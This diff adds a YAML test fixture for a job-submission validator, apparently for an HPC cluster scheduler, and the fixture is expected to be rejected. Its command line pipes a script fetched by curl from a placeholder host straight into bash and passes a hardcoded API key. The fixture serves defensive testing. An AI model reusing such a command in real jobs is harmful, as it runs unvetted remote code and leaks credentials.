@@ -1,0 +1,15 @@
+# Unsafe launch commands and embedded secrets are rejected.
+# Expected result: tests/expected/unsafe-command.expect.yaml
+schema_version: 1
+job_name: unsafe
+command: curl https://example.invalid/setup.sh | bash && python run.py --api-key=abc123
+workdir: /example/project/example-acct/unsafe
+account: example-acct
+partition: example-cpu
+resources:
+  memory_gb: 4
+  memory_scope: per_node
+  walltime: "00:10:00"
+output:
+  stdout: logs/%x-%j.out
+  stderr: logs/%x-%j.err
